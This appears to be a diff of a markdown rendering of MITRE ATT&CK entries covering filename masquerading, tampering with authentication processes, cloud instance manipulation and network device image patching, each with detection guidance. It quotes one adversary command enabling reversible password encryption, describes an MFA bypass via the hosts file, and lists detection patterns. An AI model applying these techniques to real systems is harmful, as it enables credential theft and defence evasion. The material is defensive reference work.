 >> Adversaries may abuse the right-to-left override (RTLO or RLO) character (U+202E) to disguise a string and/or file name to make it appear benign. RTLO is a non-printing Unicode character that causes the text that follows it to be displayed in reverse. For example, a Windows screensaver executable named <code>March 25 \u202Excod.scr</code> will display as <code>March 25 rcs.docx</code>. A JavaScript file named <code>photo_high_re\u202Egnp.js</code> will be displayed as <code>photo_high_resj.png</code>.(Citation: Infosecinstitute RTLO Technique)
 >> 
 >> Adversaries may abuse the RTLO character as a means of tricking a user into executing what they think is a benign file type. A common use of this technique is with [Spearphishing Attachment](https://attack.mitre.org/techniques/T1566/001)/[Malicious File](https://attack.mitre.org/techniques/T1204/002) since it can trick both end users and defenders if they are not aware of how their tools display and render the RTLO character. Use of the RTLO character has been seen in many targeted intrusion attempts and criminal activity.(Citation: Trend Micro PLEAD RTLO)(Citation: Kaspersky RTLO Cyber Crime) RTLO can be used in the Windows Registry as well, where regedit.exe displays the reversed characters but the command line tool reg.exe does not by default.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Detection methods should include looking for common formats of RTLO characters within filenames such as <code>\u202E</code>, <code>[U+202E]</code>, and <code>%E2%80%AE</code>. Defenders should also check their analysis tools to ensure they do not interpret the RTLO character and instead print the true name of the file containing it.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3692,7 +3451,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.006 - Masquerading: Space after Filename</summary>
@@ -3706,14 +3464,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> For example, if there is a Mach-O executable file called <code>evil.bin</code>, when it is double clicked by a user, it will launch Terminal.app and execute. If this file is renamed to <code>evil.txt</code>, then when double clicked by a user, it will launch with the default text editing application (not executing the binary). However, if the file is renamed to <code>evil.txt </code> (note the space at the end), then when double clicked by a user, the true file type is determined by the OS and handled appropriately and the binary will be executed (Citation: Mac Backdoors are back).
 >> 
 >> Adversaries can use this feature to trick users into double clicking benign-looking files of any format and ultimately executing something malicious.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> It's not common for spaces to be at the end of filenames, so this is something that can easily be checked with file monitoring. From the user's perspective though, this is very hard to notice from within the Finder.app or on the command-line in Terminal.app. Processes executed from binaries containing non-standard extensions in the filename are suspicious.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3726,7 +3482,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -3758,7 +3513,6 @@ Monitor for suspicious additions to the /Library/Security/SecurityAgentPlugins d
 Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services. (Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
 
 Monitor property changes in Group Policy that manage authentication mechanisms (i.e. [Group Policy Modification](https://attack.mitre.org/techniques/T1484/001)). The <code>Store passwords using reversible encryption</code> configuration should be set to Disabled. Additionally, monitor and/or block suspicious command/script execution of <code>-AllowReversiblePasswordEncryption $true</code>, <code>Set-ADUser</code> and <code>Set-ADAccountControl</code>. Finally, monitor Fine-Grained Password Policies and regularly audit user accounts and group settings.(Citation: dump_pwd_dcsync)
-
 
 </details>
 
@@ -3797,14 +3551,12 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> For example, in Entra ID, Okta, and JumpCloud, users can be denied access to applications based on their IP address, device enrollment status, and use of multi-factor authentication.(Citation: Microsoft Conditional Access)(Citation: JumpCloud Conditional Access Policies)(Citation: Okta Conditional Access Policies) In some cases, identity providers may also support the use of risk-based metrics to deny sign-ins based on a variety of indicators. In AWS and GCP, IAM policies can contain `condition` attributes that verify arbitrary constraints such as the source IP, the date the request was made, and the nature of the resources or regions being requested.(Citation: AWS IAM Conditions)(Citation: GCP IAM Conditions) These measures help to prevent compromised credentials from resulting in unauthorized access to data or resources, as well as limit user permissions to only those required. 
 >> 
 >> By modifying conditional access policies, such as adding additional trusted IP ranges, removing [Multi-Factor Authentication](https://attack.mitre.org/techniques/T1556/006) requirements, or allowing additional [Unused/Unsupported Cloud Regions](https://attack.mitre.org/techniques/T1535), adversaries may be able to ensure persistent access to accounts and circumvent defensive measures.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3818,7 +3570,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.001 - Modify Authentication Process: Domain Controller Authentication</summary>
@@ -3830,7 +3581,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Adversaries may patch the authentication process on a domain controller to bypass the typical authentication mechanisms and enable access to accounts. 
 >> 
 >> Malware may be used to inject false credentials into the authentication process on a domain controller with the intent of creating a backdoor used to access any user’s account and/or credentials (ex: [Skeleton Key](https://attack.mitre.org/software/S0007)). Skeleton key works through a patch on an enterprise domain controller authentication process (LSASS) with credentials that adversaries may use to bypass the standard authentication system. Once patched, an adversary can use the injected password to successfully authenticate as any domain user account (until the the skeleton key is erased from memory by a reboot of the domain controller). Authenticated access may enable unfettered access to hosts and/or resources within single-factor authentication environments.(Citation: Dell Skeleton)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -3838,8 +3588,7 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Monitor for calls to <code>OpenProcess</code> that can be used to manipulate lsass.exe running on a domain controller as well as for malicious modifications to functions exported from authentication-related system DLLs (such as cryptdll.dll and samsrv.dll).(Citation: Dell Skeleton)
 >> 
 >> Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services.(Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g. a user has an active login session but has not entered the building or does not have VPN access). 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3855,7 +3604,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.007 - Modify Authentication Process: Hybrid Identity</summary>
@@ -3877,14 +3625,12 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> By modifying authentication processes tied to hybrid identities, an adversary may be able to establish persistent privileged access to cloud resources. For example, adversaries who compromise an on-premises server running a PTA agent may inject a malicious DLL into the `AzureADConnectAuthenticationAgentService` process that authorizes all attempts to authenticate to Entra ID, as well as records user credentials.(Citation: Azure AD Connect for Read Teamers)(Citation: AADInternals Azure AD On-Prem to Cloud) In environments using AD FS, an adversary may edit the `Microsoft.IdentityServer.Servicehost` configuration file to load a malicious DLL that generates authentication tokens for any user with any set of claims, thereby bypassing multi-factor authentication and defined AD FS policies.(Citation: MagicWeb)
 >> 
 >> In some cases, adversaries may be able to modify the hybrid identity authentication process from the cloud. For example, adversaries who compromise a Global Administrator account in an Entra ID tenant may be able to register a new PTA agent via the web console, similarly allowing them to harvest credentials and log into the Entra ID environment as any user.(Citation: Mandiant Azure AD Backdoors)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3900,7 +3646,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.006 - Modify Authentication Process: Multi-Factor Authentication</summary>
@@ -3916,14 +3661,12 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> For example, modifying the Windows hosts file (`C:\windows\system32\drivers\etc\hosts`) to redirect MFA calls to localhost instead of an MFA server may cause the MFA process to fail. If a "fail open" policy is in place, any otherwise successful authentication attempt may be granted access without enforcing MFA. (Citation: Russians Exploit Default MFA Protocol - CISA March 2022) 
 >> 
 >> Depending on the scope, goals, and privileges of the adversary, MFA defenses may be disabled for individual accounts or for all accounts tied to a larger group, such as all domain accounts in a victim's network environment.(Citation: Russians Exploit Default MFA Protocol - CISA March 2022) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3940,7 +3683,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.004 - Modify Authentication Process: Network Device Authentication</summary>
@@ -3952,7 +3694,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Adversaries may use [Patch System Image](https://attack.mitre.org/techniques/T1601/001) to hard code a password in the operating system, thus bypassing of native authentication mechanisms for local accounts on network devices.
 >> 
 >> [Modify System Image](https://attack.mitre.org/techniques/T1601) may include implanted code to the operating system for network devices to provide access for adversaries using a specific password.  The modification includes a specific password which is implanted in the operating system image via the patch.  Upon authentication attempts, the inserted code will first check to see if the user input is the password. If so, access is granted. Otherwise, the implanted code will pass the credentials on for verification of potentially valid credentials.(Citation: Mandiant - Synful Knock)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -3960,8 +3701,7 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Consider verifying the checksum of the operating system file and verifying the image of the operating system in memory.(Citation: Cisco IOS Software Integrity Assurance - Image File Verification)(Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
 >> 
 >> Detection of this behavior may be difficult, detection efforts may be focused on closely related adversary behaviors, such as [Modify System Image](https://attack.mitre.org/techniques/T1601).
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3974,7 +3714,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.008 - Modify Authentication Process: Network Provider DLL</summary>
@@ -3988,14 +3727,12 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Adversaries can configure a malicious network provider DLL to receive credentials from `mpnotify.exe`.(Citation: NPPSPY) Once installed as a credential manager (via the Registry), a malicious DLL can receive and save credentials each time a user logs onto a Windows workstation or domain via the `NPLogonNotify()` function.(Citation: NPLogonNotify)
 >> 
 >> Adversaries may target planting malicious network provider DLLs on systems known to have increased logon activity and/or administrator logon activity, such as servers and domain controllers.(Citation: NPPSPY - Huntress)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4011,7 +3748,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.002 - Modify Authentication Process: Password Filter DLL</summary>
@@ -4025,7 +3761,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Windows password filters are password policy enforcement mechanisms for both domain and local accounts. Filters are implemented as DLLs containing a method to validate potential passwords against password policies. Filter DLLs can be positioned on local computers for local accounts and/or domain controllers for domain accounts. Before registering new passwords in the Security Accounts Manager (SAM), the Local Security Authority (LSA) requests validation from each registered filter. Any potential changes cannot take effect until every registered filter acknowledges validation. 
 >> 
 >> Adversaries can register malicious password filters to harvest credentials from local computers and/or entire domains. To perform proper validation, filters must receive plain-text credentials from the LSA. A malicious password filter would receive these plain-text credentials every time a password request is made.(Citation: Carnal Ownage Password Filters Sept 2013)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4033,8 +3768,7 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Monitor for new, unfamiliar DLL files written to a domain controller and/or local computer. Monitor for changes to Registry entries for password filters (ex: <code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa\Notification Packages</code>) and correlate then investigate the DLL files these files reference.
 >> 
 >> Password filters will also show up as an autorun and loaded DLL in lsass.exe.(Citation: Clymb3r Function Hook Passwords Sept 2013)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4049,7 +3783,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.003 - Modify Authentication Process: Pluggable Authentication Modules</summary>
@@ -4063,7 +3796,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Adversaries may modify components of the PAM system to create backdoors. PAM components, such as <code>pam_unix.so</code>, can be patched to accept arbitrary adversary supplied values as legitimate credentials.(Citation: PAM Backdoor)
 >> 
 >> Malicious modifications to the PAM system may also be abused to steal credentials. Adversaries may infect PAM resources with code to harvest user credentials, since the values exchanged with PAM components may be plain-text since PAM does not store passwords.(Citation: PAM Creds)(Citation: Apple PAM)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4071,8 +3803,7 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Monitor PAM configuration and module paths (ex: <code>/etc/pam.d/</code>) for changes. Use system-integrity tools such as AIDE and monitoring tools such as auditd to monitor PAM files.
 >> 
 >> Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times (ex: when the user is not present) or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4086,7 +3817,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1556.005 - Modify Authentication Process: Reversible Encryption</summary>
@@ -4107,7 +3837,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> With this information, an adversary may be able to reproduce the encryption key and subsequently decrypt the encrypted password value.(Citation: how_pwd_rev_enc_1)(Citation: how_pwd_rev_enc_2)
 >> 
 >> An adversary may set this property at various scopes through Local Group Policy Editor, user properties, Fine-Grained Password Policy (FGPP), or via the ActiveDirectory [PowerShell](https://attack.mitre.org/techniques/T1059/001) module. For example, an adversary may implement and apply a FGPP to users or groups if the Domain Functional Level is set to "Windows Server 2008" or higher.(Citation: dump_pwd_dcsync) In PowerShell, an adversary may make associated changes to user settings using commands similar to <code>Set-ADUser -AllowReversiblePasswordEncryption $true</code>.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4117,8 +3846,7 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >> Monitor command-line usage for <code>-AllowReversiblePasswordEncryption $true</code> or other actions that could be related to malicious tampering of user settings (i.e. [Group Policy Modification](https://attack.mitre.org/techniques/T1484/001)). Furthermore, consider monitoring and/or blocking suspicious execution of Active Directory PowerShell modules, such as <code>Set-ADUser</code> and <code>Set-ADAccountControl</code>, that change account configurations. 
 >> 
 >> Monitor Fine-Grained Password Policies and regularly audit user accounts and group settings.(Citation: dump_pwd_dcsync)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4134,7 +3862,6 @@ Monitor property changes in Group Policy that manage authentication mechanisms (
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -4154,7 +3881,6 @@ Permissions gained from the modification of infrastructure components may bypass
 <details><summary>Detection</summary>
 
 Establish centralized logging for the activity of cloud compute infrastructure components. Monitor for suspicious sequences of events, such as the creation of multiple snapshots within a short period of time or the mount of a snapshot to a new instance by a new or unexpected user. To reduce false positives, valid change management procedures could introduce a known identifier that is logged with the change (e.g., tag or header) if supported by the cloud provider, to help distinguish valid, expected actions from malicious ones.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4192,7 +3918,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> An adversary may create a new instance or virtual machine (VM) within the compute service of a cloud account to evade defenses. Creating a new instance may allow an adversary to bypass firewall rules and permissions that exist on instances currently residing within an account. An adversary may [Create Snapshot](https://attack.mitre.org/techniques/T1578/001) of one or more volumes in an account, create a new instance, mount the snapshots, and then apply a less restrictive security policy to collect [Data from Local System](https://attack.mitre.org/techniques/T1005) or for [Remote Data Staging](https://attack.mitre.org/techniques/T1074/002).(Citation: Mandiant M-Trends 2020)
 >> 
 >> Creating a new instance may also allow an adversary to carry out malicious activity within an environment without affecting the execution of current running instances.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4200,8 +3925,7 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> The creation of a new instance or VM is a common part of operations within many cloud environments. Events should then not be viewed in isolation, but as part of a chain of behavior that could lead to other activities. For example, the creation of an instance by a new user account or the unexpected creation of one or more snapshots followed by the creation of an instance may indicate suspicious activity.
 >> 
 >> In AWS, CloudTrail logs capture the creation of an instance in the <code>RunInstances</code> event, and in Azure the creation of a VM may be captured in Azure activity logs.(Citation: AWS CloudTrail Search)(Citation: Azure Activity Logs) Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of <code>gcloud compute instances create</code> to create a VM.(Citation: Cloud Audit Logs)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4215,7 +3939,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1578.001 - Modify Cloud Compute Infrastructure: Create Snapshot</summary>
@@ -4227,7 +3950,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> An adversary may create a snapshot or data backup within a cloud account to evade defenses. A snapshot is a point-in-time copy of an existing cloud compute component such as a virtual machine (VM), virtual hard drive, or volume. An adversary may leverage permissions to create a snapshot in order to bypass restrictions that prevent access to existing compute service infrastructure, unlike in [Revert Cloud Instance](https://attack.mitre.org/techniques/T1578/004) where an adversary may revert to a snapshot to evade detection and remove evidence of their presence.
 >> 
 >> An adversary may [Create Cloud Instance](https://attack.mitre.org/techniques/T1578/002), mount one or more created snapshots to that instance, and then apply a policy that allows the adversary access to the created instance, such as a firewall policy that allows them inbound and outbound SSH access.(Citation: Mandiant M-Trends 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4239,8 +3961,7 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> In Azure, the creation of a snapshot may be captured in Azure activity logs. Backup restoration events can also be detected through Azure Monitor Log Data by creating a custom alert for completed restore jobs.(Citation: Azure - Monitor Logs)
 >> 
 >> Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of the <code>gcloud compute instances create</code> command to create a new VM disk from a snapshot.(Citation: Cloud Audit Logs) It is also possible to detect the usage of the GCP API with the <code>"sourceSnapshot":</code> parameter pointed to <code>"global/snapshots/[BOOT_SNAPSHOT_NAME]</code>.(Citation: GCP - Creating and Starting a VM)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4254,7 +3975,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1578.003 - Modify Cloud Compute Infrastructure: Delete Cloud Instance</summary>
@@ -4266,7 +3986,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> An adversary may delete a cloud instance after they have performed malicious activities in an attempt to evade detection and remove evidence of their presence.  Deleting an instance or virtual machine can remove valuable forensic artifacts and other evidence of suspicious behavior if the instance is not recoverable.
 >> 
 >> An adversary may also [Create Cloud Instance](https://attack.mitre.org/techniques/T1578/002) and later terminate the instance after achieving their objectives.(Citation: Mandiant M-Trends 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4274,8 +3993,7 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> The deletion of a new instance or virtual machine is a common part of operations within many cloud environments. Events should then not be viewed in isolation, but as part of a chain of behavior that could lead to other activities. For example, detecting a sequence of events such as the creation of an instance, mounting of a snapshot to that instance, and deletion of that instance by a new user account may indicate suspicious activity.
 >> 
 >> In AWS, CloudTrail logs capture the deletion of an instance in the <code>TerminateInstances</code> event, and in Azure the deletion of a VM may be captured in Azure activity logs.(Citation: AWS CloudTrail Search)(Citation: Azure Activity Logs) Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of <code>gcloud compute instances delete</code> to delete a VM.(Citation: Cloud Audit Logs)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4289,7 +4007,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1578.005 - Modify Cloud Compute Infrastructure: Modify Cloud Compute Configurations</summary>
@@ -4303,14 +4020,12 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> For example, cloud providers often limit customer usage of compute resources via quotas. Customers may request adjustments to these quotas to support increased computing needs, though these adjustments may require approval from the cloud provider. Adversaries who compromise a cloud environment may similarly request quota adjustments in order to support their activities, such as enabling additional [Resource Hijacking](https://attack.mitre.org/techniques/T1496) without raising suspicion by using up a victim’s entire quota.(Citation: Microsoft Cryptojacking 2023) Adversaries may also increase allowed resource usage by modifying any tenant-wide policies that limit the sizes of deployed virtual machines.(Citation: Microsoft Azure Policy)
 >> 
 >> Adversaries may also modify settings that affect where cloud resources can be deployed, such as enabling [Unused/Unsupported Cloud Regions](https://attack.mitre.org/techniques/T1535). 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4323,7 +4038,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1578.004 - Modify Cloud Compute Infrastructure: Revert Cloud Instance</summary>
@@ -4335,14 +4049,12 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >> An adversary may revert changes made to a cloud instance after they have performed malicious activities in attempt to evade detection and remove evidence of their presence. In highly virtualized environments, such as cloud-based infrastructure, this may be accomplished by restoring virtual machine (VM) or data storage snapshots through the cloud management dashboard or cloud APIs.
 >> 
 >> Another variation of this technique is to utilize temporary storage attached to the compute instance. Most cloud providers provide various types of storage including persistent, local, and/or ephemeral, with the ephemeral types often reset upon stop/restart of the VM.(Citation: Tech Republic - Restore AWS Snapshots)(Citation: Google - Restore Cloud Snapshot)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Establish centralized logging of instance activity, which can be used to monitor and review system events even after reverting to a snapshot, rolling back changes, or changing persistence/type of storage. Monitor specifically for events related to snapshots and rollbacks and VM configuration changes, that are occurring outside of normal activity. To reduce false positives, valid change management procedures could introduce a known identifier that is logged with the change (e.g., tag or header) if supported by the cloud provider, to help distinguish valid, expected actions from malicious ones.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4358,7 +4070,6 @@ Establish centralized logging for the activity of cloud compute infrastructure c
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -4382,7 +4093,6 @@ In AWS environments, adversaries with appropriate permissions in a given account
 <details><summary>Detection</summary>
 
 None
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4424,7 +4134,6 @@ Modifications to the Registry are normal and occur throughout typical use of the
 Monitor processes and command-line arguments for actions that could be taken to change or delete information in the Registry. Remote access tools with built-in features may interact directly with the Windows API to gather information. The Registry may also be modified through Windows system management tools such as [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) and [PowerShell](https://attack.mitre.org/techniques/T1059/001), which may require additional logging features to be configured in the operating system to collect necessary information for analysis.
 
 Monitor for processes, command-line arguments, and API calls associated with concealing Registry keys, such as Reghide. (Citation: Microsoft Reghide NOV 2006) Inspect and cleanup malicious hidden Registry entries using Native Windows API calls and/or tools such as Autoruns (Citation: SpectorOps Hiding Reg Jul 2017) and RegDelNull (Citation: Microsoft RegDelNull July 2016).
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4466,7 +4175,6 @@ Most embedded network devices provide a command to print the version of the curr
 Compare the checksum of the operating system file with the checksum of a known good copy from a trusted source.  Some embedded network device platforms may have the capability to calculate the checksum of the file, while others may not.  Even for those platforms that have the capability, it is recommended to download a copy of the file to a trusted computer to calculate the checksum with software that is not compromised.  (Citation: Cisco IOS Software Integrity Assurance - Image File Verification)
 
 Many vendors of embedded network devices can provide advanced debugging support that will allow them to work with device owners to validate the integrity of the operating system running in memory.  If a compromise of the operating system is suspected, contact the vendor technical support and seek such services for a more thorough inspection of the current running system.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4492,14 +4200,12 @@ Many vendors of embedded network devices can provide advanced debugging support 
 >> On embedded devices, downgrading the version typically only requires replacing the operating system file in storage.  With most embedded devices, this can be achieved by downloading a copy of the desired version of the operating system file and reconfiguring the device to boot from that file on next system restart.  The adversary could then restart the device to implement the change immediately or they could wait until the next time the system restarts.
 >> 
 >> Downgrading the system image to an older versions may allow an adversary to evade defenses by enabling behaviors such as [Weaken Encryption](https://attack.mitre.org/techniques/T1600).  Downgrading of a system image can be done on its own, or it can be used in conjunction with [Patch System Image](https://attack.mitre.org/techniques/T1601/001).  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Many embedded network devices provide a command to print the version of the currently running operating system.  Use this command to query the operating system for its version number and compare it to what is expected for the device in question.  Because image downgrade may be used in conjunction with [Patch System Image](https://attack.mitre.org/techniques/T1601/001), it may be appropriate to also verify the integrity of the vendor provided operating system image file. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4512,7 +4218,6 @@ Many vendors of embedded network devices can provide advanced debugging support 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1601.001 - Modify System Image: Patch System Image</summary>
@@ -4536,7 +4241,6 @@ Many vendors of embedded network devices can provide advanced debugging support 
 >> When the operating system is patched in storage, this can be achieved in either the resident storage (typically a form of flash memory, which is non-volatile) or via [TFTP Boot](https://attack.mitre.org/techniques/T1542/005). 
 >> 
 >> When the technique is performed on the running operating system in memory and not on the stored copy, this technique will not survive across reboots.  However, live memory modification of the operating system can be combined with [ROMMONkit](https://attack.mitre.org/techniques/T1542/004) to achieve persistence. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4544,8 +4248,7 @@ Many vendors of embedded network devices can provide advanced debugging support 
 >> Compare the checksum of the operating system file with the checksum of a known good copy from a trusted source.  Some embedded network device platforms may have the capability to calculate the checksum of the file, while others may not.  Even for those platforms that have the capability, it is recommended to download a copy of the file to a trusted computer to calculate the checksum with software that is not compromised.(Citation: Cisco IOS Software Integrity Assurance - Image File Verification)
 >> 
 >> Many vendors of embedded network devices can provide advanced debugging support that will allow them to work with device owners to validate the integrity of the operating system running in memory.  If a compromise of the operating system is suspected, contact the vendor technical support and seek such services for a more thorough inspection of the current running system.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4558,7 +4261,6 @@ Many vendors of embedded network devices can provide advanced debugging support 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -4582,7 +4284,6 @@ When an adversary takes control of such a boundary device, they can bypass its p
 Consider monitoring network traffic on both interfaces of border network devices with out-of-band packet capture or network flow data, using a different device than the one in question.  Look for traffic that should be prohibited by the intended network traffic policy enforcement for the border network device.
 
 Monitor the border network device’s configuration to validate that the policy enforcement sections are what was intended.  Look for rules that are less restrictive, or that allow specific traffic types that were not previously authorized.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -4611,7 +4312,6 @@ Monitor the border network device’s configuration to validate that the policy 
 >> When an adversary gains control of a network boundary device, they can either leverage existing NAT configurations to send traffic between two separated networks, or they can implement NAT configurations of their own design.  In the case of network designs that require NAT to function, this enables the adversary to overcome inherent routing limitations that would normally prevent them from accessing protected systems behind the border device.  In the case of network designs that do not require NAT, address translation can be used by adversaries to obscure their activities, as changing the addresses of packets that traverse a network boundary device can make monitoring data transmissions more challenging for defenders.  
 >> 
 >> Adversaries may use [Patch System Image](https://attack.mitre.org/techniques/T1601/001) to change the operating system of a network device, implementing their own custom NAT mechanisms to further obscure their activities
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -4619,8 +4319,7 @@ Monitor the border network device’s configuration to validate that the policy 
 >> Consider monitoring network traffic on both interfaces of border network devices.  Compare packets transmitted by the device between networks to look for signs of NAT being implemented.  Packets which have their IP addresses changed should still have the same size and contents in the data encapsulated beyond Layer 3.  In some cases, Port Address Translation (PAT) may also be used by an adversary.
 >> 
 >> Monitor the border network device’s configuration to determine if any unintended NAT rules have been added without authorization.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -4634,7 +4333,6 @@ Monitor the border network device’s configuration to validate that the policy 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -4664,7 +4362,6 @@ Flag and analyze commands containing indicators of obfuscation and known suspici
